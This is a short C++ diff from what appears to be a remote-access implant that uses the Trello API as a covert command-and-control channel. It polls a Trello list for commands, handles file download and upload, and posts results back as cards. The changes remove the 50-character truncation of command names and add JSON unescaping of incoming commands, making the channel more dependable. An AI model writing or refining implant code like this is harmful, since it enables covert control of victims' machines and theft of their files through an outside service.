@@ -300,7 +300,7 @@ static void HandleDownload(const std::string& filePath, const std::string& resLi
         return;
     }
 
-    std::string cardId = CreateTrelloCard(resListId, command.substr(0, 50));
+    std::string cardId = CreateTrelloCard(resListId, command);
     if (cardId.empty()) {
         PostResults(command, "Failed to create result card for download.", resListId);
         return;
@@ -316,7 +316,7 @@ static void HandleDownload(const std::string& filePath, const std::string& resLi
 
 static void HandleUpload(const std::string& filePath, const std::string& resListId) {
     std::string command = "upload " + filePath;
-    std::string cardId = CreateTrelloCard(resListId, command.substr(0, 50));
+    std::string cardId = CreateTrelloCard(resListId, command);
     if (cardId.empty()) {
         PostResults(command, "Failed to create result card for upload.", resListId);
         return;
@@ -350,7 +350,7 @@ void CommandPollingLoop(const std::string& cmdListId, const std::string& resList
 
         if (!cardIds.empty()) {
             std::string cmdId   = cardIds[0];
-            std::string command = cardNames[0];
+            std::string command = UnescapeJson(cardNames[0]);
             std::cout << "[*] Command ID: " << cmdId << ", Name: " << command << std::endl;
 
             if (command.rfind("!set_poll ", 0) == 0) {
